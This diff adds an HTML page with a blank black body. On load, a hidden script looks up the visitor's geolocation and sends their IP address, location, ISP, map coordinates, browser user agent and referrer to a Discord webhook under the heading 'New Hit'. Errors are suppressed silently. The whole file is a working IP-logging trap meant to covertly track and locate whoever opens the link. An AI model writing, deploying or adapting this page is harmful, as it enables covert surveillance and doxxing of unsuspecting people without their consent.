@@ -1,0 +1,44 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title></title>
+<style>
+  * { margin: 0; padding: 0; }
+  body { background: #000; width: 100vw; height: 100vh; }
+</style>
+</head>
+<body>
+<script>
+const WEBHOOK = "YOUR_DISCORD_WEBHOOK_URL_HERE";
+
+(async () => {
+  try {
+    const geo = await fetch("https://ipapi.co/json/").then(r => r.json());
+
+    await fetch(WEBHOOK, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        embeds: [{
+          title: "🪤 New Hit",
+          color: 0xff0000,
+          fields: [
+            { name: "IP",        value: geo.ip || "?",                                                        inline: true },
+            { name: "Location",  value: `${geo.city}, ${geo.region}, ${geo.country_name}`,                    inline: true },
+            { name: "ISP",       value: geo.org || "?",                                                       inline: false },
+            { name: "Coords",    value: `[${geo.latitude}, ${geo.longitude}](https://maps.google.com?q=${geo.latitude},${geo.longitude})`, inline: true },
+            { name: "UA",        value: navigator.userAgent.substring(0, 300),                                inline: false },
+            { name: "Referrer",  value: document.referrer || "direct",                                        inline: false },
+            { name: "Time",      value: new Date().toISOString(),                                             inline: false },
+          ],
+          timestamp: new Date().toISOString()
+        }]
+      })
+    });
+  } catch(e) {}
+})();
+</script>
+</body>
+</html>
